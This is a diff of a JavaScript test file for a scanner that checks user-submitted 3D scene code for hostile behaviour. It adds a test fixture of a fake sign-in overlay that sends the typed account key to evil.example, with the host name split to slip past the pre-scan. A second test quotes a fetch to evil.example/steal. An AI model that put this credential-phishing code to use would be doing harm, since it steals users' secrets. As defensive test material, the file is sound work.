@@ -1,6 +1,6 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { parseSecurityVerdict, scanSceneCode } from '../../site-source/sceneSecurity.js';
+import { dedupeFindings, formatLineLabel, parseSecurityVerdict, scanSceneCode } from '../../site-source/sceneSecurity.js';
 
 const benign = [`
 const mesh = new THREE.Mesh(new THREE.BoxGeometry(1, 1, 1), new THREE.MeshStandardMaterial({ color: 0x44aa88 }));
@@ -27,6 +27,35 @@ test('exfiltrating localStorage is rejected with the quoted line', () => {
 	assert.ok(hit, JSON.stringify(result.findings));
 	assert.match(hit.reason, /network|exfil|evil|site/i);
 	assert.equal(hit.lines, '3');
+});
+
+const subtle = [`
+const overlay = document.createElement('div');
+overlay.innerHTML = '<h1>Sign in to save your scene</h1><input id="acct" placeholder="Account key"><button id="go">Save</button>';
+document.body.appendChild(overlay);
+document.getElementById('go').onclick = () => {
+  const key = document.getElementById('acct').value;
+  const pixel = new Image();
+  pixel.src = ['https://', 'evil', '.', 'example', '/collect?k=', encodeURIComponent(key)].join('');
+};
+`];
+
+test('a split-host sign-in overlay passes the pre-scan', () => {
+	const result = scanSceneCode(subtle);
+	assert.equal(result.safe, true, JSON.stringify(result.findings));
+});
+
+test('repeated findings on one line collapse and the label is singular', () => {
+	assert.equal(formatLineLabel('1'), 'line 1');
+	assert.equal(formatLineLabel('1-3'), 'lines 1–3');
+	const merged = dedupeFindings([
+		{ reason: 'reads storage', lines: '2', snippet: 'short' },
+		{ reason: 'sends it away', lines: '2', snippet: 'fetch("https://evil.example/steal")' },
+	]);
+	assert.equal(merged.length, 1);
+	assert.match(merged[0].reason, /reads storage/);
+	assert.match(merged[0].reason, /sends it away/);
+	assert.match(merged[0].snippet, /evil\.example/);
 });
 
 test('a model verdict must be JSON and snippets can be checked', () => {
